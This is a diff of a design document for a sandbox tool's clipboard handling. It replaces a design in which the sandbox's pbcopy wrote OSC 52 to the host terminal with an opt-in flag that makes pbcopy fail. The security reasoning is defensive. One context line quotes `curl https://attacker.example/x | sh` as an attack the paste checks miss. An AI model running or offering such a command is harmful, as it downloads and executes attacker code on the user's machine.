@@ -1,7 +1,6 @@
 # Sandvault 2 and the clipboard
 
-Status: decided with Pat on 2026-12-01 (issue #413, TASK-0033); changed
-2026-12-05 (#445), see "pbcopy through the terminal". Built: the
+Status: decided with Pat on 2026-12-01 (issue #413, TASK-0033). Built: the
 sandbox's own `pbcopy` and `pbpaste`, and `sv2 clipboard copy` and
 `sv2 clipboard paste`. This belongs to `docs/SANDVAULT2.md`, whose trust
 model it uses: the sandbox user is hostile, and the adversary who steers the
@@ -16,11 +15,9 @@ agent is patient.
 3. **Both ways.** Risk: that, and the sandbox reads whatever the user copied
    last, a password included.
 
-Everyone wants the convenience of 3 with the safety of 1. sv2 never gives
-the sandbox reads of the host clipboard except one transfer at a time,
-started by the user on the host (`sv2 clipboard paste`). Writes, case 2,
-are the host terminal's to allow: a session can write OSC 52 to it whatever
-sv2 does, so `pbcopy` uses it too when the terminal supports it.
+Everyone wants the convenience of 3 with the safety of 1. sv2 gives 1
+always, and 2 and 3 one transfer at a time, each started by the user on the
+host.
 
 ## What sv2 does
 
@@ -33,8 +30,7 @@ and `~/bin`. They keep the clipboard in a file of the sandbox account's,
 `~/.local/state/sandvault2/clipboard/general` (and `ruler`, `find`, `font`
 for `-pboard`): text only, shared by every session of the profile, readable
 by nobody else. An agent's copy command (Claude Code's `/copy`,
-copy-on-select) works, and also reaches the host clipboard through OSC 52
-when the terminal supports and allows it (below). Pasting an image into an
+copy-on-select) works, and stays in the sandbox. Pasting an image into an
 agent still finds nothing: that reads the pasteboard itself.
 
 **On the host**, two commands move text across, when the user runs them:
@@ -80,36 +76,26 @@ the sandbox chose. The checks catch text that hides what it does. They do
 not catch a plain `curl https://attacker.example/x | sh`. Read the first
 line it shows you before you paste into a terminal.
 
-## pbcopy through the terminal (OSC 52)
+## pbcopy that fails: `-C` and herdr
 
-Changed with Pat on 2026-12-05 (#445): the stand-in `pbcopy` also writes
-each copy to the terminal as OSC 52 (below), besides the sandbox's
-clipboard file. There is no option for it.
+Decided with Pat on 2026-12-06 (#445). herdr copies a selection, and the
+OSC 52 of programs in its panes, by running `pbcopy` in its client, and
+writes OSC 52 to the outer terminal itself only when `pbcopy` fails. The
+stand-in succeeds, so nothing copied in herdr reached the host clipboard.
 
-- **Why at all.** Programs that copy through `pbcopy` get a success from the
-  stand-in and stop there. herdr runs `pbcopy`, in its client, for its own
-  mouse selections and for the OSC 52 of the programs in its panes, and only
-  writes OSC 52 to the outer terminal when `pbcopy` fails. So with the
-  stand-in, nothing copied in herdr reached the host clipboard
-  (measured with herdr 0.9.5, 2026-12-05).
-- **Why no option.** Every process in a session can already write OSC 52 to
-  its terminal (below), so an option to keep `pbcopy` from doing it would
-  protect nothing: only the host terminal's setting does. An opt-in
-  `--clipboard-copy` was built and taken out for that reason.
-- **No check of the terminal.** A check (XTGETTCAP for `Ms`, then DA1)
-  was built and taken out: it could tell what a terminal can do, not what
-  its setting allows, and a terminal without OSC 52 ignores the sequence
-  anyway (measured 2026-12-05: Terminal.app, iTerm2, Ghostty, cmux, kitty
-  and WezTerm print nothing for it). It cost a wait before every session
-  and showed its query as text in Terminal.app.
-- **What pbcopy does.** It writes the clipboard file first, as always, then
-  OSC 52 to `/dev/tty`, for the `general` pasteboard only and up to 1 MiB.
-  It exits 0 once the file is written: with no terminal (a daemon) or a
-  failed write, the copy is in the sandbox's clipboard only.
-- **Not for `sv2 clipboard paste`.** That runs the stand-in to bring the
-  host clipboard in; the launcher sets `SV2_NO_OSC52` so it does not send
-  it back out. The tests set it too, or `cargo test` would write to the
-  clipboard of whoever runs it.
+With `SV2_PBCOPY_DECLINE` set, the stand-in `pbcopy` reads its input, writes
+nothing and exits 1, without a message (herdr draws on the same terminal).
+A program that falls back to OSC 52 then copies through the terminal
+(below); one that does not just fails. `sv2 -C` (`--clipboard-copy`) sets
+it for the session, and herdr's wrapper (`sv2/agents/herdr/run.sh`) always
+does, so its server and panes inherit it. Without it, `pbcopy` keeps copies
+in the sandbox, so a script that calls it does not replace the host
+clipboard.
+
+An earlier version (#446, reverted) had `pbcopy` write OSC 52 itself, on
+the grounds that any process in a session can: so every program that called
+`pbcopy` replaced the host clipboard. Failing instead leaves that to the
+programs that ask the terminal themselves.
 
 ## Why there is no clipboard bridge
 
